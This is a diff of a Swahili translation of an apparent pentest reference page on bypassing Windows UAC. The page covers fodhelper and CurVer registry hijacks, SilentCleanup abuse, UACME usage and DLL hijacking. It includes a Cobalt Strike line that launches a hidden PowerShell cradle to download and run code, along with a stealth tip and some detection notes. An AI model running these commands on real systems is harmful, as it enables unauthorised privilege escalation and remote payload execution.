@@ -1,4 +1,4 @@
-# <span class="translation-source-anchor" id="uac---udhibiti-wa-akaunti-ya-mtumiaji"></span><span class="translation-source-anchor" id="uac---user-account-control"></span>UAC - Udhibiti wa Akaunti za Mtumiaji
+# <span class="translation-source-anchor" id="uac---user-account-control"></span>UAC - Udhibiti wa Akaunti za Mtumiaji
 
 {{#include ../../banners/hacktricks-training.md}}
 
@@ -34,7 +34,7 @@ UAC inapowashwa, mtumiaji msimamizi hupewa tokeni 2: tokeni ya mtumiaji wa kawai
 
 **Sera za usalama za ndani** ("secpol.msc" kwenye mifumo mingi) husanidiwa kwa chaguomsingi ili **kuzuia watumiaji wasio wasimamizi kusakinisha programu**. Hii inamaanisha kwamba hata kama mtumiaji asiye msimamizi anaweza kupakua kisakinishi cha programu yako, hataweza kukiendesha bila akaunti ya msimamizi.
 
-### <span class="translation-source-anchor" id="funguo-za-registry-za-kulazimisha-uac-kuomba-kupandishwa-kwa-kiwango-cha-ruhusa"></span><span class="translation-source-anchor" id="registry-keys-to-force-uac-to-ask-for-elevation"></span>Vifunguo vya Sajili vya Kulazimisha UAC Kuomba Kupandishwa Kiwango
+### <span class="translation-source-anchor" id="registry-keys-to-force-uac-to-ask-for-elevation"></span>Vifunguo vya Sajili vya Kulazimisha UAC Kuomba Kupandishwa Kiwango
 
 Kama mtumiaji wa kawaida asiye na haki za msimamizi, unaweza kuhakikisha kwamba akaunti ya "kawaida" **inaombwa kutoa kitambulisho na UAC** inapojaribu kutekeleza vitendo fulani. Kitendo hiki kitahitaji kurekebisha **vifunguo vya sajili** fulani, ambavyo vinahitaji ruhusa za msimamizi, isipokuwa kama kuna **njia ya kukwepa UAC**, au mshambuliaji tayari ameingia kama msimamizi.
 
@@ -51,11 +51,11 @@ Vifunguo na maingizo ya sajili unayopaswa kubadilisha ni haya yafuatayo (pamoja 
 
 Hili pia linaweza kufanywa mwenyewe kupitia zana ya Sera ya Usalama ya Ndani. Baada ya kubadilishwa, shughuli za usimamizi humwomba mtumiaji aingize tena kitambulisho chake.
 
-### <span class="translation-source-anchor" id="dokezo"></span><span class="translation-source-anchor" id="note"></span>Kumbuka
+### <span class="translation-source-anchor" id="note"></span>Kumbuka
 
 **Udhibiti wa Akaunti ya Mtumiaji si mpaka wa usalama.** Kwa hiyo, watumiaji wa kawaida hawawezi kutoka kwenye akaunti zao na kupata haki za msimamizi bila kutumia unyonyaji wa kupandisha haki za ndani.
 
-### <span class="translation-source-anchor" id="mwombe-mtumiaji-ufikiaji-kamili-wa-kompyuta"></span><span class="translation-source-anchor" id="ask-for-full-computer-access-to-a-user"></span>Mwombe mtumiaji akuruhusu 'ufikiaji kamili wa kompyuta'
+### <span class="translation-source-anchor" id="ask-for-full-computer-access-to-a-user"></span>Mwombe mtumiaji akuruhusu 'ufikiaji kamili wa kompyuta'
 
 ```powershell
 hostname | Set-Clipboard
@@ -93,7 +93,7 @@ Kukwepa UAC kunahitajika katika hali ifuatayo: **UAC imewashwa, mchakato wako un
 
 Ni muhimu kutaja kwamba **ni vigumu zaidi kukwepa UAC ikiwa imewekwa kwenye kiwango cha juu zaidi cha usalama (Daima) kuliko ikiwa imewekwa kwenye viwango vingine vyovyote (Chaguomsingi).**
 
-### <span class="translation-source-anchor" id="uchunguzi-wa-haraka-kutoka-kwa-medium-integrity-shell"></span><span class="translation-source-anchor" id="fast-triage-from-a-medium-integrity-shell"></span>Uchunguzi wa haraka kutoka kwenye ganda lenye uadilifu wa wastani
+### <span class="translation-source-anchor" id="fast-triage-from-a-medium-integrity-shell"></span>Uchunguzi wa haraka kutoka kwenye ganda lenye uadilifu wa wastani
 
 Kabla ya kujaribu kukwepa, thibitisha kuwa uko katika hali inayofaa na linganisha muundo wa mfumo wa kompyuta na mbinu zinazojulikana kufanya kazi:
 
@@ -106,7 +106,7 @@ powershell -c "Get-ItemProperty 'HKLM:\SOFTWARE\Microsoft\Windows NT\CurrentVers
 schtasks /Query /TN "\Microsoft\Windows\DiskCleanup\SilentCleanup"
 ```
 
-Vidokezo vya vitendo:
+Maelezo ya kiutendaji:
 - Ikiwa `EnableLUA=0`, huhitaji kukwepa: tokeni yoyote ya msimamizi inaweza kuomba uadilifu wa juu moja kwa moja.
 - `ConsentPromptBehaviorAdmin=2` au `5` ndiyo hali ya kawaida kwa mbinu za kujipandisha ruhusa kiotomatiki au za kukwepa zinazotumia COM.
 - `Always Notify` huongeza ugumu, lakini bado unapaswa kujaribu muundo husika badala ya kudhani kuwa hautafaulu: UACME bado hufuatilia baadhi ya mbinu `AlwaysNotify compatible` kwenye miundo ya kisasa ya Windows.<sup>[[3]](#references)</sup>
@@ -140,7 +140,7 @@ Mlolongo wa hatua unaoweza kutumika ni:<sup>[[11]](#references)[[12]](#reference
 
 Fuatilia mfuatano mfupi wa hatua badala ya kutafuta tu jozi ya programu inayojiinua kiotomatiki: uundaji wa mchakato kupitia RPC ya ndani ya AppInfo, maulizo ya `ProcessDebugObjectHandle`, kujitenga/kuunganisha tena kitatuzi, tukio la uundaji wa utatuzi linalotokea mara moja, kunakili vishikio, na mchakato mtoto ambaye mzazi aliyerekodiwa haulingani na mchakato uliotekeleza API za uundaji.<sup>[[12]](#references)</sup>
 
-### <span class="translation-source-anchor" id="rahisi-sana-uac-bypass-ufikiaji-kamili-wa-mfumo-wa-faili"></span><span class="translation-source-anchor" id="very-basic-uac-bypass-full-file-system-access"></span>"Kukwepa" UAC kwa **urahisi** (ufikiaji kamili wa mfumo wa faili)
+### <span class="translation-source-anchor" id="very-basic-uac-bypass-full-file-system-access"></span>"Kukwepa" UAC kwa **urahisi** (ufikiaji kamili wa mfumo wa faili)
 
 Ikiwa una shell ya mtumiaji aliye ndani ya kikundi cha Administrators, unaweza **kuambatisha kishiriki cha C$** kupitia SMB (mfumo wa faili) kwenye diski mpya ya ndani, na utapata **ufikiaji wa kila kitu kilicho ndani ya mfumo wa faili** (hata folda ya nyumbani ya Administrator).
 
@@ -155,7 +155,7 @@ cd C$
 dir \\127.0.0.1\c$\Users\Administrator\Desktop
 ```
 
-### <span class="translation-source-anchor" id="uac-bypass-kwa-kutumia-cobalt-strike"></span><span class="translation-source-anchor" id="uac-bypass-with-cobalt-strike"></span>Kukwepa UAC kwa kutumia Cobalt Strike
+### <span class="translation-source-anchor" id="uac-bypass-with-cobalt-strike"></span>Kukwepa UAC kwa kutumia Cobalt Strike
 
 Mbinu za Cobalt Strike zitafanya kazi tu ikiwa UAC haijawekwa katika kiwango chake cha juu zaidi cha usalama
 
@@ -173,7 +173,7 @@ runasadmin uac-cmstplua powershell.exe -nop -w hidden -c "IEX ((new-object net.w
 
 **Empire** na **Metasploit** pia zina moduli kadhaa za **kukwepa** **UAC**.
 
-### <span class="translation-source-anchor" id="interfaces-za-com-zilizoinuliwa-icmluautil--cmstplua"></span><span class="translation-source-anchor" id="elevated-com-interfaces-icmluautil--cmstplua"></span>Violesura vya COM vilivyoinuliwa (`ICMLuaUtil` / `CMSTPLUA`)
+### <span class="translation-source-anchor" id="elevated-com-interfaces-icmluautil--cmstplua"></span>Violesura vya COM vilivyoinuliwa (`ICMLuaUtil` / `CMSTPLUA`)
 
 Vipengee vya COM vinavyojiinua kiotomatiki bado ni njia ya vitendo ya kutumia UAC katika matoleo ya kisasa. UACME bado inafuatilia `ICMLuaUtil` kama inayofanya kazi katika matoleo ya sasa ya Windows, na zana za mashambulizi zinaendelea kurekebisha `CMSTPLUA` kwa kuchanganya mchakato wa eneo-kazi unaoingiliana, utekelezaji wa biti 64, na wakati mwingine kujifanya kuwa PEB/mchakato mwingine kabla ya kuita COM Elevation Moniker.<sup>[[3]](#references)</sup>
 
@@ -186,7 +186,7 @@ Vidokezo vya vitendo:
 
 Nyaraka na zana katika [https://github.com/wh0amitz/KRBUACBypass](https://github.com/wh0amitz/KRBUACBypass)
 
-### <span class="translation-source-anchor" id="exploits-za-kubypass-uac"></span><span class="translation-source-anchor" id="uac-bypass-exploits"></span>Matumizi mabaya ya kupita UAC
+### <span class="translation-source-anchor" id="uac-bypass-exploits"></span>Matumizi mabaya ya kupita UAC
 
 [**UACME**](https://github.com/hfiref0x/UACME) ni mkusanyiko wa mbinu za kupita UAC. Iunde kwa Visual Studio au MSBuild; ujenzi huunda faili kadhaa zinazoweza kutekelezwa (kwa mfano, `Source\Akagi\output\x64\Debug\Akagi.exe`), kwa hivyo chagua mbinu inayofaa kwa toleo la mfumo lengwa.<sup>[[3]](#references)</sup>\
 Kuwa mwangalifu: baadhi ya mbinu za kupita UAC huanzisha programu zinazoonekana au madirisha ya maulizo yanayoweza kumtahadharisha mtumiaji.<sup>[[3]](#references)</sup>
@@ -213,7 +213,7 @@ Akagi64.exe 33 C:\Windows\System32\cmd.exe
 - `WinPwnage` hulinganisha kwa haraka build ya ndani na mbinu zake za UAC zinazojulikana, jambo linalofaa kwa kuondoa PoC zisizofanya kazi mapema.<sup>[[4]](#references)</sup>
 - `UACME` bado ndiyo katalogi bora ya umma ya kuoanisha mbinu ya kupita UAC na build mahususi. Toleo la 3.7.1 liliongeza mbinu za 83–85, huku toleo lililotangulia likijaribu tena mbinu zilizokuwepo kwenye **Windows 11 25H2**; angalia tena jedwali la mbinu na maelezo ya toleo badala ya kudhani kuwa PoC ya zamani bado inafanya kazi bila mabadiliko.<sup>[[3]](#references)[[9]](#references)</sup>
 
-### <span class="translation-source-anchor" id="minyororo-ya-wnfuiaccess-inayoweza-kutumika-na-always-notify-uacme-371"></span><span class="translation-source-anchor" id="always-notify-capable-wnfuiaccess-chains-uacme-371"></span>Minyororo ya WNF/UIAccess inayoweza kufanya kazi hata ikiwa Always Notify imewashwa (UACME 3.7.1)
+### <span class="translation-source-anchor" id="always-notify-capable-wnfuiaccess-chains-uacme-371"></span>Minyororo ya WNF/UIAccess inayoweza kufanya kazi hata ikiwa Always Notify imewashwa (UACME 3.7.1)
 
 `Always Notify` haizuii kila njia ya kupita UAC. UACME 3.7.1 inatekeleza mbinu tatu mpya za x64 zinazochanganya hali ya mazingira/protokali inayodhibitiwa na mtumiaji na tabia ya kazi zilizopangwa au UIAccess yenye ruhusa za juu, na kuzibainisha zote kuwa `AlwaysNotify compatible`:<sup>[[3]](#references)[[9]](#references)</sup>
 
@@ -264,15 +264,15 @@ Remove-Item -Path "HKCU:\Software\Classes\ms-settings\Shell\Open" -Recurse -Forc
 
 </details>
 Notes:
-- Works when the current user is a member of Administrators and UAC level is default/lenient (not Always Notify with extra restrictions).
-- Use the `sysnative` path to start a 64-bit PowerShell from a 32-bit process on 64-bit Windows.
-- Payload can be any command (PowerShell, cmd, or an EXE path). Avoid prompting UIs for stealth.
+- Hufanya kazi ikiwa mtumiaji wa sasa ni mwanachama wa Administrators na kiwango cha UAC ni chaguomsingi/rahisi (si Always Notify yenye vizuizi vya ziada).
+- Tumia njia ya `sysnative` kuanzisha PowerShell ya biti 64 kutoka kwa mchakato wa biti 32 kwenye Windows ya biti 64.
+- Payload inaweza kuwa amri yoyote (PowerShell, cmd, au njia ya EXE). Epuka violesura vya kuuliza mtumiaji kwa ajili ya kujificha.
 
-#### <span class="translation-source-anchor" id="computerdefaultsexe-trigger-kwa-handler-ileile-ya-ms-settings"></span><span class="translation-source-anchor" id="computerdefaultsexe-trigger-for-the-same-ms-settings-handler"></span>Kuanzisha kupitia `ComputerDefaults.exe` kwa kidhibiti kilekile cha `ms-settings`
+#### <span class="translation-source-anchor" id="computerdefaultsexe-trigger-for-the-same-ms-settings-handler"></span>Kuanzisha kupitia `ComputerDefaults.exe` kwa kidhibiti kilekile cha `ms-settings`
 
 `ComputerDefaults.exe` hutumia uhusiano uleule wa `ms-settings\Shell\Open\command` wa kila mtumiaji kama `fodhelper.exe`.<sup>[[13]](#references)[[14]](#references)</sup> Baada ya kuweka amri chaguomsingi na thamani tupu ya `DelegateExecute` iliyo hapo juu, tumia `Start-Process "$env:WINDIR\System32\ComputerDefaults.exe"` kama njia mbadala ya kuanzisha; usirudie usanidi wa sajili.<sup>[[13]](#references)[[14]](#references)</sup> Masharti ya msimamizi mwenye uadilifu wa kati na sera ya UAC yaliyo kwenye maelezo ya `fodhelper.exe` hapo juu bado yanatumika.<sup>[[2]](#references)[[3]](#references)</sup> UACME inaorodhesha njia hii ya kuanzisha kuanzia Windows 10 RS4 (build 17134), kwa hiyo ithibitishe kwenye build lengwa.<sup>[[3]](#references)</sup>
 
-#### <span class="translation-source-anchor" id="curverextension-hijack-variant-hkcu-pekee"></span><span class="translation-source-anchor" id="curverextension-hijack-variant-hkcu-only"></span>Aina ya utekaji ya CurVer/kiendelezi (HKCU pekee)
+#### <span class="translation-source-anchor" id="curverextension-hijack-variant-hkcu-only"></span>Aina ya utekaji ya CurVer/kiendelezi (HKCU pekee)
 
 Sampuli za hivi majuzi zinazotumia vibaya `fodhelper.exe` huepuka `DelegateExecute` na badala yake **huelekeza upya ProgID ya `ms-settings`** kupitia thamani ya `CurVer` ya kila mtumiaji. Binari inayojiinua kiotomatiki bado hutafuta kidhibiti chini ya `HKCU`, kwa hiyo tokeni ya msimamizi haihitajiki ili kuweka funguo:<sup>[[5]](#references)</sup>
 
@@ -293,7 +293,7 @@ schtasks /create /sc hourly /tn "OneDrive Startup Task" /rl highest /tr "cmd /c 
 
 Aina hii bado husafisha programu ya kushusha faili na kuacha mizigo iliyowekwa tu, hivyo utambuzi hutegemea kufuatilia **utekaji wa `CurVer`**, kuchezea `ConsentPromptBehaviorAdmin`, kuunda vighairi vya Defender, au kazi zilizopangwa zinazofungua kwa usimbuaji PowerShell kwenye kumbukumbu.<sup>[[5]](#references)</sup>
 
-### <span class="translation-source-anchor" id="uac-bypass-kupitia-task-ya-silentcleanup-hkcuenvironmentwindir"></span><span class="translation-source-anchor" id="uac-bypass-via-silentcleanup-task-hkcuenvironmentwindir"></span>Kukwepa UAC kupitia kazi ya `SilentCleanup` (`HKCU\Environment\windir`)
+### <span class="translation-source-anchor" id="uac-bypass-via-silentcleanup-task-hkcuenvironmentwindir"></span>Kukwepa UAC kupitia kazi ya `SilentCleanup` (`HKCU\Environment\windir`)
 
 `SilentCleanup` huzindua `cleanmgr.exe` kwa ruhusa za juu zaidi na kupanua `%windir%` kutoka kwenye mazingira ya mtumiaji. Ukidhibiti `HKCU\Environment\windir`, unaweza kuelekeza upanuzi huo kwenye amri yoyote na kupata uadilifu wa juu bila kisanduku cha idhini.<sup>[[8]](#references)</sup> Njia hii bado inafaa kujaribiwa kwenye matoleo ya hivi karibuni kwa kuwa UACME bado inaorodhesha mbinu hii kuwa hai, na ufuatiliaji wa hivi majuzi wa masuala unaonyesha kuwa Windows 11 24H2 huenda ikahitaji marekebisho madogo tu ya nukuu.<sup>[[3]](#references)</sup>
 
@@ -305,7 +305,7 @@ reg delete "HKCU\Environment" /v windir /f
 
 Ikiwa kazi itaweka njia ndani ya nukuu kwenye build hiyo, jaribu tena huku programu ya kutekeleza ikiishia na nukuu (kwa mfano `cmd.exe"`). Safisha `HKCU\Environment\windir` kila mara baada ya majaribio.
 
-#### <span class="translation-source-anchor" id="udukuzi-mwingine-wa-uac"></span><span class="translation-source-anchor" id="more-uac-bypass"></span>Njia nyingine za kukwepa UAC
+#### <span class="translation-source-anchor" id="more-uac-bypass"></span>Njia nyingine za kukwepa UAC
 
 Njia nyingi za zamani za kukwepa UAC zinazotumia mtiririko wa UI, vitu vya COM, au mwingiliano wa eneo-kazi zinahitaji **kipindi kamili cha mwingiliano** na mwathiriwa; ganda la kawaida la `nc.exe` au huduma inayoendeshwa katika **Session 0** mara nyingi haitoshi.
 
@@ -315,32 +315,32 @@ Mara nyingi unaweza kutatua hili kwa kutumia kipindi cha **meterpreter** . Hamia
 
 (_explorer.exe_ inapaswa kufanya kazi)
 
-### <span class="translation-source-anchor" id="udukuzi-wa-uac-kupitia-gui"></span><span class="translation-source-anchor" id="uac-bypass-with-gui"></span>Kukwepa UAC kwa kutumia GUI
+### <span class="translation-source-anchor" id="uac-bypass-with-gui"></span>Kukwepa UAC kwa kutumia GUI
 
 Ikiwa una ufikiaji wa **GUI, unaweza kukubali tu kidokezo cha UAC** kinapoonekana; huhitaji kabisa mbinu ya kiufundi ya kukwepa UAC. Kwa hiyo, kupata kipindi cha GUI mara nyingi kunatosha kushinda usumbufu wa kiutendaji unaosababishwa na UAC.
 
 Zaidi ya hayo, ukipata kipindi cha GUI ambacho mtu alikuwa akikitumia (huenda kupitia RDP), kuna **baadhi ya zana zitakazokuwa zinaendeshwa kama msimamizi** ambazo unaweza **kuendesha** **cmd** , kwa mfano, **kama msimamizi** moja kwa moja bila kuulizwa tena na UAC, kama ilivyo kwa [**https://github.com/oski02/UAC-GUI-Bypass-appverif**](https://github.com/oski02/UAC-GUI-Bypass-appverif). Huenda hii ikawa **ya siri zaidi**.
 
-### <span class="translation-source-anchor" id="udukuzi-wa-uac-wa-brute-force-wenye-kelele-nyingi"></span><span class="translation-source-anchor" id="noisy-brute-force-uac-bypass"></span>Kukwepa UAC kwa brute-force yenye kelele
+### <span class="translation-source-anchor" id="noisy-brute-force-uac-bypass"></span>Kukwepa UAC kwa brute-force yenye kelele
 
 Ikiwa kelele inakubalika, zana kama [**ForceAdmin**](https://github.com/Chainski/ForceAdmin) inaweza kuomba ruhusa za juu mara kwa mara hadi mtumiaji akubali.
 
-### <span class="translation-source-anchor" id="bypass-yako-mwenyewe---mbinu-ya-msingi-ya-uac-bypass"></span><span class="translation-source-anchor" id="your-own-bypass---basic-uac-bypass-methodology"></span>Mbinu yako mwenyewe ya kukwepa UAC - Mbinu ya msingi
+### <span class="translation-source-anchor" id="your-own-bypass---basic-uac-bypass-methodology"></span>Mbinu yako mwenyewe ya kukwepa UAC - Mbinu ya msingi
 
 Ukiangalia **UACME** , utaona kwamba **mbinu nyingi za kukwepa UAC hutumia vibaya utekaji wa DLL** (mara nyingi kwa kufanya programu-jalizi iliyoinuliwa ipakie DLL inayodhibitiwa na mshambuliaji kutoka kwenye njia inayoweza kuandikika). [Soma hili ili ujifunze jinsi ya kupata udhaifu wa utekaji wa DLL](../windows-local-privilege-escalation/dll-hijacking/index.html).
 
 1. Tafuta programu-jalizi inayoweza **kujiinua kiotomatiki** (hakikisha kwamba ikiendeshwa, hufanya kazi katika kiwango cha uadilifu wa juu).
 2. Ukitumia procmon, tafuta matukio ya "**NAME NOT FOUND**" ambayo yanaweza kuathiriwa na **utekaji wa DLL**.
-3. Huenda ukahitaji **kuandika** DLL ndani ya baadhi ya **njia zilizolindwa** (kama C:\Windows\System32) ambako huna ruhusa za kuandika. Unaweza kukwepa hili kwa kutumia:
+3. Huenda utahitaji **kuandika** DLL ndani ya baadhi ya **njia zilizolindwa** (kama vile C:\Windows\System32) ambako huna ruhusa za kuandika. Unaweza kukwepa hili kwa kutumia:
    1. **wusa.exe**: Windows 7, 8 na 8.1. Hukuwezesha kutoa yaliyomo kwenye faili ya CAB ndani ya njia zilizolindwa (kwa sababu zana hii huendeshwa katika kiwango cha uadilifu wa juu).
    2. **IFileOperation**: Windows 10.
 4. Andaa **skripti** ya kunakili DLL yako ndani ya njia iliyolindwa na kuendesha programu-jalizi iliyo hatarini na inayojinua kiotomatiki.
 
-### <span class="translation-source-anchor" id="mbinu-nyingine-ya-uac-bypass"></span><span class="translation-source-anchor" id="another-uac-bypass-technique"></span>Mbinu nyingine ya kukwepa UAC
+### <span class="translation-source-anchor" id="another-uac-bypass-technique"></span>Mbinu nyingine ya kukwepa UAC
 
 Inahusisha kufuatilia iwapo **programu-jalizi inayojinua kiotomatiki** inajaribu **kusoma** kutoka kwenye **rejista** **jina/njia** ya **programu-jalizi** au **amri** ya **kuendeshwa** (hili linavutia zaidi ikiwa programu-jalizi hutafuta taarifa hii ndani ya **HKCU**).
 
-### <span class="translation-source-anchor" id="uac-bypass-kupitia-syswow64iscsicplexe--dll-hijack-kwa-user-path"></span><span class="translation-source-anchor" id="uac-bypass-via-syswow64iscsicplexe--user-path-dll-hijack"></span>Kukwepa UAC kupitia utekaji wa DLL wa `SysWOW64\iscsicpl.exe` + `PATH` ya mtumiaji
+### <span class="translation-source-anchor" id="uac-bypass-via-syswow64iscsicplexe--user-path-dll-hijack"></span>Kukwepa UAC kupitia utekaji wa DLL wa `SysWOW64\iscsicpl.exe` + `PATH` ya mtumiaji
 
 `C:\Windows\SysWOW64\iscsicpl.exe` ya biti 32 ni programu-jalizi **inayojinua kiotomatiki** inayoweza kutumiwa vibaya kupakia `iscsiexe.dll` kwa kufuata mpangilio wa utafutaji. Ikiwa unaweza kuweka `iscsiexe.dll` hasidi ndani ya folda **inayoweza kuandikwa na mtumiaji** , kisha urekebishe `PATH` ya mtumiaji wa sasa (kwa mfano kupitia `HKCU\Environment\Path`) ili folda hiyo itafutwe, Windows inaweza kupakia DLL ya mshambuliaji ndani ya mchakato wa `iscsicpl.exe` ulioinuliwa **bila kuonyesha kidokezo cha UAC**.<sup>[[1]](#references)[[6]](#references)</sup>
 
@@ -362,7 +362,7 @@ Mawazo ya kugundua:
 - Tafuta `iscsiexe.dll` katika maeneo **yanayodhibitiwa na mtumiaji** kama vile `%TEMP%` au `%LOCALAPPDATA%\Microsoft\WindowsApps`.
 - Linganisha uzinduzi wa `iscsicpl.exe` na michakato tanzu isiyotarajiwa au upakiaji wa DLL kutoka nje ya saraka za kawaida za Windows.
 
-### <span class="translation-source-anchor" id="utafiti-mpya-zaidi-unaofaa-kuchunguzwa-kando"></span><span class="translation-source-anchor" id="newer-research-worth-checking-separately"></span>Utafiti mpya unaofaa kuchunguzwa kando
+### <span class="translation-source-anchor" id="newer-research-worth-checking-separately"></span>Utafiti mpya unaofaa kuchunguzwa kando
 
 Baadhi ya minyororo ya mashambulizi ya baada ya 2024 haifanani tena na utekaji nyara wa kawaida wa sajili ya `HKCU\Software\Classes`. Kwa mfano, uchafuzi wa akiba ya muktadha wa uanzishaji unaweza kuunganisha **kubadilisha ramani ya hifadhi** na **uelekezaji upya wa DLL** ili kutoka kiwango cha uadilifu cha kati hadi cha juu kupitia UI zinazoaminika / faili zinazotekelezeka zinazojipa ruhusa za juu kiotomatiki kama vile `ctfmon.exe` na walengwa wa baadaye kama `fodhelper.exe`. Badala ya kurudia PoC kubwa hapa, angalia mifano fupi ya mzigo katika:
 
@@ -370,7 +370,7 @@ Baadhi ya minyororo ya mashambulizi ya baada ya 2024 haifanani tena na utekaji n
 ../windows-local-privilege-escalation/windows-c-payloads.md
 {{#endref}}
 
-### <span class="translation-source-anchor" id="utekaji-wa-herufi-ya-kiendeshi-wa-administrator-protection-preview-kupitia-ramani-ya-kifaa-cha-dos-ya-kila-kipindi-cha-kuingia"></span><span class="translation-source-anchor" id="administrator-protection-preview-drive-letter-hijack-via-per-logon-session-dos-device-map"></span>Ulinzi wa Msimamizi (hakikisho) wa utekaji nyara wa herufi ya hifadhi kupitia ramani ya kifaa cha DOS kwa kila kipindi cha kuingia
+### <span class="translation-source-anchor" id="administrator-protection-preview-drive-letter-hijack-via-per-logon-session-dos-device-map"></span>Ulinzi wa Msimamizi (hakikisho) wa utekaji nyara wa herufi ya hifadhi kupitia ramani ya kifaa cha DOS kwa kila kipindi cha kuingia
 
 > [!NOTE]
 > Kufikia Agosti 2026, Microsoft bado inaeleza Ulinzi wa Msimamizi kama **hakikisho la Insider**: utoaji wa Oktoba 2025 ulirudishwa nyuma na umepangwa kufanyika baadaye. Thibitisha kuwa **Hali ya Idhini ya Msimamizi yenye ulinzi wa Msimamizi** imewashwa kweli na kwamba kifaa kimewashwa upya kabla ya kujaribu minyororo hii; nambari ya toleo la kawaida la 25H2 pekee haithibitishi kuwa kipengele hiki kinatumika.<sup>[[10]](#references)</sup>
@@ -410,7 +410,7 @@ logman stop AdminProtectionTrace -ets
 
 
 
-### <span class="translation-source-anchor" id="input-ya-secure-desktop-inayopitishwa-kupitia-ring-ya-shared-memory-inayoweza-kuandikwa"></span><span class="translation-source-anchor" id="secure-desktop-input-forwarded-through-a-writable-shared-memory-ring"></span>Ingizo la eneo-kazi salama linalopitishwa kupitia mzunguko wa kumbukumbu ya pamoja unaoweza kuandikwa
+### <span class="translation-source-anchor" id="secure-desktop-input-forwarded-through-a-writable-shared-memory-ring"></span>Ingizo la eneo-kazi salama linalopitishwa kupitia mzunguko wa kumbukumbu ya pamoja unaoweza kuandikwa
 
 Kisaidizi cha eneo-kazi salama kinaweza kudhoofisha kidokezo cha UAC ikiwa mtumiaji mwenye uadilifu wa kati anaweza kuandika kwenye IPC yake ya ingizo. Katika muundo wa Steam ulioripotiwa, `IClientSecureDesktop::BStartStreaming` huanzisha `secure_desktop_capture.exe` kama SYSTEM kwenye `winsta0\winlogon`. Hufichua `Global\SecureDesktopInput_mem-IPCWrapper` yenye ufikiaji `GENERIC_ALL` kwa watumiaji; kisaidizi hutumia maingizo ya mzunguko na kuita `SendInput` kwenye eneo-kazi salama. Hii ni tofauti na UIAccess au kubadilisha `PromptOnSecureDesktop`: ingizo hupitishwa na mchakato ambao tayari unaendeshwa humo. Tazama [uanzishaji wa IPC ya huduma](../windows-local-privilege-escalation/abusing-auto-updaters-and-ipc.md#shared-memory-bootstrap-into-privileged-service-ipc) ili kuona jinsi mteja anavyofikia kidhibiti hiki. <sup>[[15]](#references)[[16]](#references)</sup>
 
